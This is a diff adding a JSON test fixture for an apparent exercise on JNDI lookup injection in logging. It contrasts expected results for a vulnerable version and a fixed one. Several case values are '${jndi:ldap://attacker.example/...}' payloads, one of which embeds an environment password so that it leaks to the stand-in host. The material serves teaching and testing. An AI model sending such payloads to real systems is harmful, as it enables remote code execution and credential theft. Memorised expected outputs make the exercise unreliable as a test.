@@ -1,0 +1,97 @@
+{
+  "env": {
+    "DB_PASSWORD": "fake-db-pass"
+  },
+  "cases": {
+    "normal": {
+      "path": "/",
+      "ua": "Mozilla/5.0"
+    },
+    "attack": {
+      "path": "/",
+      "ua": "${jndi:ldap://attacker.example/a}"
+    },
+    "leak": {
+      "path": "/",
+      "ua": "${jndi:ldap://attacker.example/${env:DB_PASSWORD}}"
+    },
+    "quiz": {
+      "path": "/${env:DB_PASSWORD}",
+      "ua": "Mozilla/5.0"
+    }
+  },
+  "exercise": {
+    "normal": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua=Mozilla/5.0"
+      ],
+      "calls": [],
+      "ran": []
+    },
+    "attack": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua=done"
+      ],
+      "calls": [
+        "ldap://attacker.example/a"
+      ],
+      "ran": [
+        "攻撃者のプログラムが動いた"
+      ]
+    },
+    "leak": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua="
+      ],
+      "calls": [
+        "ldap://attacker.example/fake-db-pass"
+      ],
+      "ran": []
+    },
+    "quiz": {
+      "status": "200 OK",
+      "log": [
+        "GET /fake-db-pass ua=Mozilla/5.0"
+      ],
+      "calls": [],
+      "ran": []
+    }
+  },
+  "solution": {
+    "normal": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua=Mozilla/5.0"
+      ],
+      "calls": [],
+      "ran": []
+    },
+    "attack": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua=${jndi:ldap://attacker.example/a}"
+      ],
+      "calls": [],
+      "ran": []
+    },
+    "leak": {
+      "status": "200 OK",
+      "log": [
+        "GET / ua=${jndi:ldap://attacker.example/${env:DB_PASSWORD}}"
+      ],
+      "calls": [],
+      "ran": []
+    },
+    "quiz": {
+      "status": "200 OK",
+      "log": [
+        "GET /${env:DB_PASSWORD} ua=Mozilla/5.0"
+      ],
+      "calls": [],
+      "ran": []
+    }
+  }
+}
